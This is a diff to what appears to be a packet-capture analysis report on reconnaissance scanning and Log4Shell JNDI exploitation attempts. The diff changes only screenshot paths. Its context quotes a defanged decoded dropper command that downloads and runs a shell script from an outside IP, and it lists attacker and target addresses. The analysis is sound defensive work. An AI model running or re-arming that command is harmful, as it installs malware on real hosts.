@@ -30,7 +30,7 @@ Two captures were analyzed. In the first, HTTP User-Agent analysis exposed a hos
 
 **Analyst note:** `172.16.172.132` shows a clear recon-then-enumeration pattern — scanning with Nmap, then fuzzing web paths with Wfuzz against the same target.
 
-![Anomalous User-Agents](./screenshots/01-useragent-anomalies.png)
+![Anomalous User-Agents](./01-useragent-anomalies.png)
 
 ## 3. Part 2 — Log4Shell (JNDI) Detection (`http.pcapng`)
 
@@ -56,7 +56,7 @@ All matching requests targeted **`198.71.247[.]91`** from multiple external sour
 | `20.71.156[.]146` | URL-encoded payload in the request path |
 | `177.185.117[.]129`, `61.175.202[.]154` | `curl` User-Agent; payload carried elsewhere in the request |
 
-![JNDI filter results](./screenshots/02-jndi-filter.png)
+![JNDI filter results](./02-jndi-filter.png)
 
 ### Payload analysis (earliest attempt)
 Payload extracted from the HTTP stream (defanged):
@@ -74,8 +74,8 @@ wget hxxp://62.210.130[.]250/lh.sh;chmod +x lh.sh;./lh.sh
 | 2 | The `/Basic/Command/Base64/` path follows the format of a public Log4Shell exploit toolkit, instructing the LDAP server to return the encoded command |
 | 3 | The victim would download `lh.sh` from `62.210.130[.]250`, make it executable, and run it — a typical dropper pattern for installing malware |
 
-![HTTP stream payload](./screenshots/03-http-stream-payload.png)
-![CyberChef decode](./screenshots/04-cyberchef-decode.png)
+![HTTP stream payload](./03-http-stream-payload.png)
+![CyberChef decode](./04-cyberchef-decode.png)
 
 ### Was the exploit successful?
 ```
@@ -83,7 +83,7 @@ ip.addr == 62.210.130.250
 ```
 **Result: 0 packets.** The target never connected to the download server, so there is no evidence in this capture that the payload executed.
 
-![No callback to download server](./screenshots/05-no-callback-check.png)
+![No callback to download server](./05-no-callback-check.png)
 
 ## 4. Indicators of Compromise
 
